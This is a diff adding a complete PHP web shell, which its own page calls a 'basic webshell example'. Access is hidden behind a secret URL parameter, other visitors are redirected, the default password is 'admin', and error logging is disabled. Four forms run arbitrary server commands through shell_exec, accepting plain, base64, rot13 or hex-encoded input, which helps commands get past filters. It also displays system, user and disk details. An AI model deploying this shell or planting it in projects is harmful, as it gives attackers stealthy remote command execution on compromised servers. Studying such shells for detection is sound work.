@@ -1,0 +1,523 @@
+<?php
+
+//To get to the login page, you must access this PHP file by passing the following parameter and value: v=01
+//Example: http://localhost/BasicWebshell.php?v=01
+//The Default password to login is:admin
+
+ini_set('session.use_only_cookies',  1);
+ini_set('session.use_trans_sid',	 0);
+ini_set('session.cookie_httponly',   1);
+ini_set('session.cookie_samesite',   'Strict');
+
+$is_https = (!empty($_SERVER['HTTPS']) && $_SERVER['HTTPS'] !== 'off') || (isset($_SERVER['SERVER_PORT']) && (int)$_SERVER['SERVER_PORT'] === 443);
+ini_set('session.cookie_secure', $is_https ? 1 : 0);
+
+error_reporting(0);
+ini_set('display_errors', 0);
+ini_set('log_errors', 0);
+
+session_start();
+
+$required_param   = 'v';
+$required_value   = '01';
+$correct_hash	 = '$2y$12$XdKcHGo3jnXEliFLVuE0muQUpV8airKvxQos/CumjZ1HoqmS8RXPW'; //admin
+$session_lifetime = 600; //10 minutes before you have to login again
+
+$action_url = '?' . htmlspecialchars($required_param, ENT_QUOTES, 'UTF-8') . '=' . htmlspecialchars($required_value,  ENT_QUOTES, 'UTF-8');
+
+//Requires ?v=01 in the URL
+if (!isset($_GET[$required_param]) || $_GET[$required_param] !== $required_value)
+{
+	header('Location: index.html');
+	exit();
+}
+
+if (isset($_GET['logout']))
+{
+	session_unset();
+	session_destroy();
+	header('Location: index.html');
+	exit();
+}
+
+if (isset($_SESSION['last_activity']) && (time() - $_SESSION['last_activity'] > $session_lifetime))
+{
+	session_unset();
+	session_destroy();
+	session_start();
+}
+
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && !isset($_SESSION['authenticated']))
+{
+	$input_password = $_POST['password'] ?? '';
+	if (password_verify($input_password, $correct_hash))
+	{
+		session_regenerate_id(true);
+		$_SESSION['authenticated']  = true;
+		$_SESSION['last_activity']  = time();
+	}
+}
+
+$submitted	= '';
+$output	   = '';
+$input_values = [
+	'input1' => '',
+	'input2' => '',
+	'input3' => '',
+	'input4' => '',
+];
+
+function getsysteminfo()
+{
+	return php_uname('a');
+};
+
+function getserver()
+{
+	return getenv("SERVER_SOFTWARE");
+};
+
+function ex($in)
+{
+	$out = '';
+
+	if(function_exists('exec'))
+	{
+		exec($in,$out);
+		$out = join("\n",$out);
+	}
+	elseif(function_exists('passthru'))
+	{
+		ob_start();
+		passthru($in);
+		$out = ob_get_contents();
+		ob_end_clean();
+	}
+	elseif(function_exists('system'))
+	{
+		ob_start();
+		system($in);
+		$out = ob_get_contents();
+		ob_end_clean();
+	}
+	elseif(function_exists('shell_exec'))
+	{
+		$out = shell_exec($in);
+	}
+	elseif(is_resource($f = popen($in,"r")))
+	{
+		$out = "";
+		while(!@feof($f))
+		{
+			$out .= fread($f,1024);
+		}
+		pclose($f);
+	}
+	return $out;
+}
+
+function getuser()
+{
+	$out = get_current_user();
+	if($out!="SYSTEM")
+	{
+		if(($out=ex('id'))==''){$out = "uid=".getmyuid()."(".get_current_user().") gid=".getmygid();};
+	}
+	return $out;
+};
+
+function pwd()
+{
+	$cwd = getcwd();
+	if($u=strrpos($cwd,'/'))
+	{
+		if($u!=strlen($cwd)-1)
+		{
+			return $cwd.'/';
+		}
+		else
+		{
+			return $cwd;
+		};
+	}
+	elseif($u=strrpos($cwd,'\\'))
+	{
+		if($u!=strlen($cwd)-1)
+		{
+			return $cwd.'\\';
+		}
+		else
+		{
+			return $cwd;
+		};
+	};
+}
+
+function view_size($size)
+{
+	if($size >= 1073741824)
+	{
+		$size = @round($size / 1073741824 * 100) / 100 . " GB";
+	}
+	elseif($size >= 1048576)
+	{
+		$size = @round($size / 1048576 * 100) / 100 . " MB";
+	}
+	elseif($size >= 1024)
+	{
+		$size = @round($size / 1024 * 100) / 100 . " KB";
+	}
+	else
+	{
+		$size = $size . " B";
+	}
+	return $size;
+}
+
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_SESSION['authenticated']))
+{
+	if (isset($_POST['submit_input1']))
+	{
+		$submitted = 'input1';
+		$input_values['input1'] = $_POST['input1'] ?? '';
+		if (trim($input_values['input1']) === '')
+		{
+			$output = "You wrote nothing!";
+		}
+		else
+		{
+			$output = shell_exec($input_values['input1']);
+		}
+
+	}
+	elseif (isset($_POST['submit_input2']))
+	{
+		$submitted = 'input2';
+		$input_values['input2'] = $_POST['input2'] ?? '';
+		if (trim($input_values['input2']) === '')
+		{
+			$output = "You wrote nothing!";
+		}
+		else
+		{
+			$output = shell_exec(base64_decode($input_values['input2']));
+		}
+
+	}
+	elseif (isset($_POST['submit_input3']))
+	{
+		$submitted = 'input3';
+		$input_values['input3'] = $_POST['input3'] ?? '';
+		if (trim($input_values['input3']) === '')
+		{
+			$output = "You wrote nothing!";
+		}
+		else
+		{
+			$output = shell_exec(str_rot13($input_values['input3']));
+		}
+
+	}
+	elseif (isset($_POST['submit_input4']))
+	{
+		$submitted = 'input4';
+		$input_values['input4'] = $_POST['input4'] ?? '';
+		if (trim($input_values['input4']) === '')
+		{
+			$output = "You wrote nothing!";
+		}
+		else
+		{
+			$output = shell_exec(hex2bin($input_values['input4']));
+		}
+	}
+}
+
+if (isset($_SESSION['authenticated']))
+{
+	$_SESSION['last_activity'] = time();
+}
+?>
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+	<meta charset="UTF-8">
+	<title>Protected Page</title>
+	<style>
+
+		body {
+			font-family: Arial, sans-serif;
+			margin: 0;
+			padding: 20px;
+			background-color: #000000;
+			color: #f0f0f0;
+		}
+
+		.login-container {
+			max-width: 400px;
+			margin: 50px auto;
+			padding: 20px;
+			border: 1px solid #444;
+			border-radius: 5px;
+			background-color: #1a1a1a;
+		}
+
+		.login-container h2 {
+			color: #f0f0f0;
+			margin-top: 0;
+		}
+
+		.login-container input[type="password"] {
+			width: 100%;
+			padding: 10px;
+			margin-bottom: 10px;
+			box-sizing: border-box;
+			background-color: #2C2C2C;
+			border: 1px solid #555;
+			border-radius: 3px;
+			color: #f0f0f0;
+		}
+
+		.login-container input[type="password"]::placeholder {
+			color: #aaa;
+		}
+
+		.login-container button {
+			width: 100%;
+			padding: 10px;
+			background-color: #FFA500;
+			color: #000;
+			border: none;
+			border-radius: 3px;
+			cursor: pointer;
+			font-size: 14px;
+			font-weight: bold;
+			transition: background-color 0.3s;
+		}
+
+		.login-container button:hover {
+			background-color: #FF8C00;
+		}
+
+		.protected-container {
+			max-width: 600px;
+			margin: 0 auto;
+			padding: 20px;
+		}
+
+		.protected-container h2 {
+			color: #f0f0f0;
+			text-align: center;
+		}
+
+		.inputs-wrapper {
+			display: flex;
+			flex-direction: column;
+			gap: 20px;
+			align-items: center;
+			margin-top: 30px;
+		}
+
+		.input-group {
+			display: flex;
+			flex-direction: column;
+			gap: 10px;
+			width: 100%;
+			max-width: 500px;
+		}
+
+		.input-group label {
+			font-weight: bold;
+			margin-bottom: 5px;
+			color: #f0f0f0;
+		}
+
+		.input-group textarea {
+			padding: 10px;
+			border: 1px solid #2a6b6b;
+			border-radius: 3px;
+			font-family: monospace;
+			resize: vertical;
+			background-color: #0D3333;
+			color: #c8f0f0;
+		}
+
+		.input-group textarea::placeholder {
+			color: #6aabab;
+		}
+
+		.input-group button {
+			padding: 10px 20px;
+			background-color: #FFA500;
+			color: #000000;
+			border: none;
+			border-radius: 3px;
+			cursor: pointer;
+			font-size: 14px;
+			font-weight: bold;
+			transition: background-color 0.3s;
+		}
+
+		.input-group button:hover {
+			background-color: #FF8C00;
+		}
+
+		.output-block {
+			margin-top: 8px;
+			padding: 12px;
+			background-color: #111;
+			border: 1px solid #FFA500;
+			border-radius: 3px;
+			color: #c8f0f0;
+			font-family: monospace;
+			font-size: 13px;
+			white-space: pre-wrap;
+			word-break: break-word;
+			min-height: 64px;
+			width: 65vw;
+			position: relative;
+			left: 50%;
+			transform: translateX(-50%);
+			max-height: 400px;
+			overflow-y: auto;
+		}
+
+		.output-label {
+			font-size: 12px;
+			color: #FFA500;
+			margin-top: 8px;
+			margin-bottom: 2px;
+		}
+
+		.logout-link {
+			display: block;
+			margin-top: 30px;
+			text-align: center;
+		}
+
+		.logout-link a {
+			color: #FFA500;
+			text-decoration: none;
+			font-weight: bold;
+		}
+
+		.logout-link a:hover {
+			color: #FF8C00;
+			text-decoration: underline;
+		}
+	</style>
+</head>
+<body>
+
+<?php if (!isset($_SESSION['authenticated'])): ?>
+	<div class="login-container">
+		<h2>Enter Password</h2>
+		<form method="POST" action="<?php echo $action_url; ?>">
+			<input type="password" name="password" placeholder="Enter password" autocomplete="current-password" required>
+			<button type="submit">Submit</button>
+		</form>
+	</div>
+
+<?php else: ?>
+
+	<div class="protected-container">
+		<h2>Welcome! This is a basic webshell example</h2>
+		<h2>All forms below use shell_exec</h2>
+		<h2 style=color:#FFBDB6>Basic System Info:</h2>
+		<font size=4 color=#524AF2>Uname -a:</font>
+		<font size=4 color=#FFB4F9><b><?php echo getsysteminfo();?></b></font>
+		<br />
+		<br />
+		<font size=4 color=#524AF2>Server:</font>
+		<font size=4 color=#FFB4F9><b><?php echo getserver();?></b></font>
+		<br />
+		<br />
+		<font size=4 color=#524AF2>User:</font>
+		<font size=4 color=#FFB4F9><b><?php echo getuser();?></b></font>
+		<br />
+		<br />
+		<font size=4 color=#524AF2>Pwd:</font>
+		<font size=4 color=#FFB4F9><b><?php if(strlen($u=pwd())>45){echo "...".substr($u,strlen($u)-40,40);}else{echo $u;};?></b></font>
+		<br />
+		<br />
+		<font size=4 color=#524AF2>PHP Version:</font>
+		<b><font size=4 color=#FFB4F9><?php echo phpversion();?></font></b>
+		<br />
+		<br />
+		<font size=4 color=#524AF2 size=4>Total Space:</font>
+		<b><font size=4 color=#FFB4F9><?php echo view_size(disk_total_space(getcwd()));?></font></b>
+		<br />
+		<br />
+		<font size=4 color=#524AF2 size=4>Free Space:</font>
+		<b><font size=4 color=#FFB4F9><?php echo view_size(diskfreespace(getcwd()));?></font></b>
+		<br />
+		<br />
+
+		<div class="logout-link">
+			<a href="<?php echo $action_url; ?>&amp;logout=true">Logout</a>
+		</div>
+
+		<div class="inputs-wrapper">
+
+			<form method="POST" action="<?php echo $action_url; ?>" style="width: 100%; max-width: 500px;">
+				<div class="input-group">
+					<label for="input1">Try to run: whoami</label>
+					<textarea id="input1" name="input1" rows="4"><?php echo htmlspecialchars($input_values['input1'], ENT_QUOTES, 'UTF-8'); ?></textarea>
+					<button type="submit" name="submit_input1">RUN</button>
+					<?php if ($submitted === 'input1'): ?>
+						<p class="output-label">Output:</p>
+						<pre class="output-block"><?php echo htmlspecialchars($output, ENT_QUOTES, 'UTF-8'); ?></pre>
+					<?php endif; ?>
+				</div>
+			</form>
+
+			<br />
+
+			<form method="POST" action="<?php echo $action_url; ?>" style="width: 100%; max-width: 500px;">
+				<div class="input-group">
+					<label for="input2">Try to run: d2hvYW1p</label>
+					<label for="input2">This form uses base64_decode</label>
+					<textarea id="input2" name="input2" rows="4"><?php echo htmlspecialchars($input_values['input2'], ENT_QUOTES, 'UTF-8'); ?></textarea>
+					<button type="submit" name="submit_input2">RUN</button>
+					<?php if ($submitted === 'input2'): ?>
+						<p class="output-label">Output:</p>
+						<pre class="output-block"><?php echo htmlspecialchars($output, ENT_QUOTES, 'UTF-8'); ?></pre>
+					<?php endif; ?>
+				</div>
+			</form>
+
+			<br />
+
+			<form method="POST" action="<?php echo $action_url; ?>" style="width: 100%; max-width: 500px;">
+				<div class="input-group">
+					<label for="input3">Try to run: jubnzv</label>
+					<label for="input3">This form uses str_rot13</label>
+					<textarea id="input3" name="input3" rows="4"><?php echo htmlspecialchars($input_values['input3'], ENT_QUOTES, 'UTF-8'); ?></textarea>
+					<button type="submit" name="submit_input3">RUN</button>
+					<?php if ($submitted === 'input3'): ?>
+						<p class="output-label">Output:</p>
+						<pre class="output-block"><?php echo htmlspecialchars($output, ENT_QUOTES, 'UTF-8'); ?></pre>
+					<?php endif; ?>
+				</div>
+			</form>
+
+			<br />
+
+			<form method="POST" action="<?php echo $action_url; ?>" style="width: 100%; max-width: 500px;">
+				<div class="input-group">
+					<label for="input4">Try to run: 77686f616d69</label>
+					<label for="input4">This form uses hex</label>
+					<textarea id="input4" name="input4" rows="4"><?php echo htmlspecialchars($input_values['input4'], ENT_QUOTES, 'UTF-8'); ?></textarea>
+					<button type="submit" name="submit_input4">RUN</button>
+					<?php if ($submitted === 'input4'): ?>
+						<p class="output-label">Output:</p>
+						<pre class="output-block"><?php echo htmlspecialchars($output, ENT_QUOTES, 'UTF-8'); ?></pre>
+					<?php endif; ?>
+				</div>
+			</form>
+		</div>
+	</div>
+<?php endif; ?>
+</body>
+</html>
